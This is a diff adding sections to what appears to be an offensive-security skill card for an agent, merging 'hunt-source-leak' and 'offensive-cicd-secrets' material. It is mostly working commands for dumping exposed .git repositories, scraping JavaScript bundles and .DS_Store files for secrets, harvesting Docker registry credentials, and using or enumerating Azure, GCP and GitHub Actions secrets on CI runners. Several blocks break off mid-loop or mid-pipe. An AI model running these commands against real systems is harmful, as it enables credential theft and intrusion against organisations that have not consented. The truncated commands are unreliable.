@@ -136,6 +136,127 @@ wc -l leak_rows.tsv; sha256sum leaks_git.json | tee leak.sha256
 grep -c . probe.txt; grep '^HIT' probe.txt || true
 ```
 
+### 补充：hunt-source-leak 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-source-leak/SKILL.md`（15131 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Phase 4 — .git Exposure**
+
+```bash
+# Check if .git directory is accessible
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/.git/HEAD" | grep -q "ref:" && echo "[+] .git exposed!"
+
+# If exposed, reconstruct repo
+# Tool: git-dumper
+pip3 install git-dumper
+git-dumper "https://$TARGET/.git/" /tmp/dumped-repo/
+
+# Grep for secrets in all git history
+cd /tmp/dumped-repo && \
+  git log --all --oneline 2>/dev/null | head -20
+  git grep -i "password\|secret\|api_key\|token" $(git rev-list --all) 2>/dev/null | head -30
+
+# trufflehog on git history
+trufflehog git file:///tmp/dumped-repo/ 2>/dev/null | head -50
+```
+
+**Phase 6 — .DS_Store File Listing**
+
+```bash
+# .DS_Store files on macOS-deployed web servers reveal directory structure
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/.DS_Store" | xxd | head -10
+
+# Parse .DS_Store to extract filenames
+pip3 install ds_store
+python3 -c "
+from ds_store import DSStore
+with DSStore.open('/tmp/ds_store_test', 'r') as d:
+    for entry in d:
+        print(entry.filename)
+"
+
+# Recursive .DS_Store enumeration
+# Tool: https://github.com/lijiejie/ds_store_exp
+```
+
+**Phase 7 — webpack Chunk Analysis**
+
+```bash
+# Download and analyze webpack chunks for hardcoded values
+# Find chunk files
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -Eo '"[^"]*\.chunk\.js"' | tr -d '"' | while read chunk; do
+  echo "Analyzing: $chunk"
+  curl --max-time 30 --connect-timeout 10 -s "https://$TARGET$chunk" | \
+    grep -oE '"(api_key|apiKey|secret|password|token|key)"\s*:\s*"[^"]+"' | head -5
+done
+
+# Also grep for internal hostnames
+curl --max-time 30 --connect-timeout 10 -s "https://$TARGET/static/js/main.*.js" | \
+  grep -oE '"(https?://[^"]*internal[^"]*|http://[^"]*localhost[^"]*)"' | sort -u
+
+# Base64 秘密：复用上面 main.*.js 拉取管道 + grep -oE '[A-Za-z0-9+/]{32,}={0,2}'
+```
+
+### 补充：offensive-cicd-secrets 的可执行细节
+
+> 源卡 `hermes-skills/security/offensive-cicd-secrets/SKILL.md`（25081 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Docker Registry Credential Theft**
+
+```bash
+# Check Docker configuration for stored credentials
+cat ~/.docker/config.json 2>/dev/null | jq '.'
+# Look for credHelpers, credStore, and direct auths entries
+
+# Extract from Docker credential helpers
+docker-credential-gcr list 2>/dev/null
+docker-credential-ecr-login list 2>/dev/null
+docker-credential-desktop list 2>/dev/null
+
+# For each credential helper, get the stored credentials
+for helper in gcr ecr-login desktop secretservice pass; do
+    echo "=== docker-credential-$helper ==="
+    echo "" | docker-credential-$helper list 2>/dev/null | \
+      jq -r 'keys[]' 2>/dev/null | while read registry; do
+```
+
+**Service Connections and Runner Tokens**
+
+```bash
+# Azure DevOps service connections -- credentials injected as env vars
+echo "ARM_CLIENT_ID: $ARM_CLIENT_ID"
+echo "ARM_CLIENT_SECRET: ${ARM_CLIENT_SECRET:0:8}..."
+az login --service-principal -u "$ARM_CLIENT_ID" -p "$ARM_CLIENT_SECRET" -t "$ARM_TENANT_ID"
+az role assignment list --assignee "$ARM_CLIENT_ID" --output table
+
+# GCP service account keys on runners
+find / -name "*.json" -exec grep -l "private_key_id" {} \; 2>/dev/null
+gcloud auth print-access-token --impersonate-service-account=TARGET@PROJECT.iam.gserviceaccount.com
+
+# AWS cross-account role assumption
+aws sts get-caller-identity
+```
+
+**Platform-Specific Credential Stores**
+
+```bash
+# GitHub Actions secrets are injected as environment variables
+# They are masked in logs but accessible programmatically
+
+# List all secrets available to the workflow (names only, via API)
+curl -sS -H "Authorization: token $GITHUB_TOKEN" \
+  -H "Accept: application/vnd.github+json" \
+  "https://api.github.com/repos/$GITHUB_REPOSITORY/actions/secrets" | jq '.secrets[].name'
+
+# Organization-level secrets
+curl -sS -H "Authorization: token $GITHUB_TOKEN" \
+  "https://api.github.com/orgs/$ORG/actions/secrets" | jq '.secrets[].name'
+
+# Repository environment secrets
+curl -sS -H "Authorization: token $GITHUB_TOKEN" \
+  "https://api.github.com/repos/$GITHUB_REPOSITORY/environments" | \
+```
+
 ## 四、升级路径
 
 | 拿到什么 | 下一步 | 交给谁 |
